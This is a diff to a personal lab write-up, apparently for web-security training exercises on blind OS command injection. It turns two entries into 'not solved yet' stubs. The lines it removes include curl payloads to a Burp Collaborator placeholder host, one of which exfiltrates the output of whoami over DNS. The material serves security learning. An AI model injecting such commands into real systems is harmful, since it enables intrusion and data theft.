@@ -155,21 +155,9 @@ OS command injection is a vulnerability that occurs when an application places u
 <details>
 <summary>4. Blind OS command injection with out-of-band interaction</summary>
 
-**What I did:**
+Status: Todo — not solved yet.
 
-Status: Todo — requires Burp Collaborator (Burp Suite Professional).
-
-**Why it worked:** no visible difference at all; the command sends data to an attacker-controlled server (Burp Collaborator).
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | Command + `curl http://BURP_COLLABORATOR_SUBDOMAIN.burpcollaborator.net/` | Collaborator interaction received |
-
-**Screenshots:**
-
-None yet — screenshots go in `images/04-blind-out-of-band-interaction/`.
+Screenshots: none yet.
 
 </details>
 
@@ -178,20 +166,8 @@ None yet — screenshots go in `images/04-blind-out-of-band-interaction/`.
 <details>
 <summary>5. Blind OS command injection with out-of-band data exfiltration</summary>
 
-**What I did:**
+Status: Todo — not solved yet.
 
-Status: Todo — requires Burp Collaborator (Burp Suite Professional).
-
-**Why it worked:** the command exfiltrates data via DNS/HTTP to Burp Collaborator because nothing else is visible.
-
-**Payloads:**
-
-| Step | Input | Output |
-|------|-------|--------|
-| 1 | Command + `curl http://$(whoami).BURP_COLLABORATOR_SUBDOMAIN.burpcollaborator.net/` | DNS exfiltration |
-
-**Screenshots:**
-
-None yet — screenshots go in `images/05-blind-out-of-band-data-exfiltration/`.
+Screenshots: none yet.
 
 </details>
